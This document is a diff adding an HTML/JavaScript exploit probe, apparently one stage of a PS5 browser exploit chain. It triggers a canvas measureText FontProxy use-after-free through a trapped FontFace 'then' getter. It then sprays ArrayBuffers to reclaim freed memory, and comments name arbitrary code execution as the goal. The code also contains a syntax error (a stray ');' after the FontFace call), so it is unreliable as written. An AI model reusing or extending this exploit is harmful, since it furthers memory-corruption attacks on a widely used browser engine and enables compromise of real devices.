@@ -1,0 +1,113 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p887 — CVE-2026-112637 / bug 323377: CanvasRenderingContext2DBase
+// measureText() FontProxy UAF via reentrant FontFace promise.
+//
+// UPSTREAM PATCH 673f4df5f2 (Nov 4 2026): fontProxy() returns a RAW
+// pointer to the FontProxy stored in the top State. measureText holds
+// it across font loading; the font-loaded promise CAN call JS (the
+// FontFace `then` getter fires) which saves states -> the Vector<State>
+// backing reallocs -> the FontProxy pointer (inside the OLD backing)
+// is freed. measureText then fetches metrics through the freed proxy.
+//
+// The exact upstream regression test shape (from the patch):
+//   - FontFace('MyTestFam', 'local(Helvetica)')   (async load!)
+//   - context.save(); context.lineWidth = 0.5;    (heap state stack)
+//   - context.font = '10px MyTestFam';
+//   - trap FontFace.prototype.then with a ONE-SHOT getter that does
+//     save() x18 + lineWidth mutations (forces realloc)
+//   - context.measureText('a');   <-- UAF window
+//
+// PS5 relevance: build is pre-Nov-2026 616-era fork => almost certainly
+// VULNERABLE. We already own the FontFace family (p599) and Canvas UAF
+// (p635/p812). This bug is the BRIDGE: freed state-stack buffer reclaim
+// with ArrayBuffers = fake FontProxy->FontCascadeptr = ACE-grade target.
+//
+// BEACON LAW: last beacon names the death stage.
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){ try{ new Image().src='/beacon/p887-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){} say('['+tag+'] '+d); }
+
+function round1(useSpray, nSaves){
+  bk('T' + (useSpray?'S':'0') + nSaves, 'meas round saves=' + nSaves + ' spray=' + (useSpray?'Y':'N'));
+  // seed: giant blob URL font — must be async (local() may resolve sync)
+  var blobFont = new FontFace('MyTestFam_p887_' + nSaves,
+    'url(data:font/woff2;base64,d09GMgABAAAAAARsABAAAAABAAAAAAAAAAQAAAAAAAAAAAAAAAAAAAAAAAAAAAAABmAARCAZgICAiAEBNgDAAEIAAAQIAAobAAAABMEAFaFeAGCAAGgCAAAFaCRtZHRvAAAAsgAAABEAAAAGYm8zcAAAAJAAAACMdmU0YwAAANAAAAAhAAAAHHFodGlsAAAAoAAAAA4AAAAQZ29zcgAAAJAAAAAYAAAACnVuaWZsZWEDAACAAAAAF2JkZGF0YQAAACwAAAAiAAAABXNwaW5AAAAF4AAAAAKAACA)';
+  );
+  blobFont.loaded;
+  document.fonts.add(blobFont);
+
+  var ctx = document.createElement('canvas').getContext('2d');
+  ctx.save();
+  ctx.lineWidth = 0.5;                       // force heap copy of state
+  ctx.font = '10px ' + blobFont.family;
+
+  var reentered = false;
+  try{
+    Object.defineProperty(FontFace.prototype, 'then', {
+      configurable: true,
+      get: function(){
+        if (reentered) return undefined;
+        reentered = true;
+        for (var i = 0; i < nSaves; i++){
+          ctx.save();
+          ctx.lineWidth = 1 + i;
+          if (useSpray){
+            var ab = new ArrayBuffer(768);   // reclaim class candidate
+            new Uint32Array(ab)[0] = 0x53505241 + i;
+          }
+        }
+        reentered = false;
+        return undefined;
+      }
+    });
+  }catch(e){ bk('TRAP-ERR', String(e).slice(0,50)); }
+
+  var m = null;
+  try{
+    m = ctx.measureText('a');
+  }catch(e){
+    bk('TMEAS-ERR', String(e).slice(0,60));
+  }
+  // beacon the returned metrics — if any is NaN/absurd, the freed read
+  // returned attacker/inert bytes through the alias
+  if (m){
+    bk('T' + (useSpray?'S':'0') + nSaves + 'R',
+       'w=' + m.width.toPrecision(8) +
+       ' aA=' + m.actualBoundingBoxAscent.toPrecision(6) +
+       ' aD=' + m.actualBoundingBoxDescent.toPrecision(6));
+  }else{
+    bk('T' + (useSpray?'S':'0') + nSaves + 'R', 'metrics NULL');
+  }
+  try{
+    ctx.fillText('p', 4, 12);              // exercise drawTextInternal too
+    bk('T' + (useSpray?'S':'0') + nSaves + 'D', 'fillText survived');
+  }catch(e){
+    bk('T' + (useSpray?'S':'0') + nSaves + 'D-ERR', String(e).slice(0,60));
+  }
+}
+
+function main(){
+  bk('BOOT', 'measureText FontProxy UAF (CVE-2026-112637)');
+  // census
+  var c = document.createElement('canvas').getContext('2d');
+  bk('S1', 'measureText=' + typeof c.measureText + ' FontFace=' + typeof FontFace);
+
+  // upstream ladder: the upstream fixture uses 18; ladder wider for the realloc
+  // threshold. (nSaves beyond that cost nothing extra.)
+  [2, 8, 18, 40, 100].forEach(function(n){
+    return round1(false, n);
+  });
+  // spray variant: reclaim attempt — the OLD state-stack backing sized
+  // (capacity recomputed at grow) — try common AB class sizes
+  [18, 40].forEach(function(n){
+    return round1(true, n);
+  });
+  bk('DONE', 'all rounds survived — realloc/UAF did not fire on 14.23');
+}
+main();
+</script>
+</body>
+</html>
